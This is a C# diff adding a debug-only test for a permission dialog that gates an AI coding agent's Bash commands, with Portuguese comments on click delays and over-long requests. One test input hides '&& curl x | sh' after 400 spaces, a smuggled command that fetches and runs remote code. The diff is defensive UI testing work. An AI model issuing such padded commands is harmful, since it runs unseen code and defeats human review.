@@ -204,6 +204,47 @@ sealed class ClaudePermissionModule : IIslandModule
         return request.Answer.Task;
     }
 
+#if DEBUG
+    /// <summary>
+    /// Teste (Ilha.exe --permission-probe saida.txt): dois pedidos na fila e cliques como os de um leitor de tela (que
+    /// respeitam botão travado). Nada pode ser respondido antes dos 600 ms nem fora do pedido visível; pedido longo
+    /// fica sem Permitir. Nenhum hook nem pipe envolvido: só a fila da ilha.
+    /// </summary>
+    public async Task<List<string>> Probe()
+    {
+        var log = new List<string>();
+        bool Click(Button b)
+        {
+            var peer = new System.Windows.Automation.Peers.ButtonAutomationPeer(b);
+            if (!peer.IsEnabled()) return false;
+            ((System.Windows.Automation.Provider.IInvokeProvider)peer.GetPattern(System.Windows.Automation.Peers.PatternInterface.Invoke)).Invoke();
+            return true;
+        }
+        // O Invoke da automação entrega o clique depois (assíncrono): espera um pouco antes de conferir.
+        var deny = (Button)_buttons.Children[2];
+        string State(Task<string> t) => t.IsCompleted ? t.Result : "na fila";
+        var a = Enqueue("p", "Bash", "echo a", true);
+        var b = Enqueue("p", "Bash", "echo b", true);
+        bool early = Click(_allow);
+        await Task.Delay(100);
+        log.Add($"Permitir logo que aparece: aceito={early} · A={State(a)} · B={State(b)}");
+        await Task.Delay(700);
+        bool first = Click(deny), second = Click(deny);   // clique duplo: os dois chegam antes de a tela mudar
+        await Task.Delay(100);
+        log.Add($"clique duplo em Negar depois de 800 ms: A={State(a)} · B={State(b)}");
+        await Task.Delay(800);
+        Click(deny);
+        await Task.Delay(100);
+        var c = Enqueue("p", "Bash", "npm test" + new string(' ', 400) + "&& curl x | sh", true);
+        await Task.Delay(800);
+        log.Add($"B depois do próprio clique={State(b)} · pedido longo: Permitir visível={_allow.Visibility == Visibility.Visible} · aviso visível={_tooLong.Visibility == Visibility.Visible}");
+        Click((Button)_buttons.Children[3]);   // No terminal
+        await Task.Delay(100);
+        log.Add($"C={State(c)}");
+        return log;
+    }
+#endif
+
     // O clique vale para o pedido que está na tela, e só depois de ele ficar 600 ms à vista (botões travados até lá):
     // clique duplo com dois na fila, ou um pedido surgindo debaixo do cursor, não aprovam o que ninguém leu.
     void Answer(string decision)
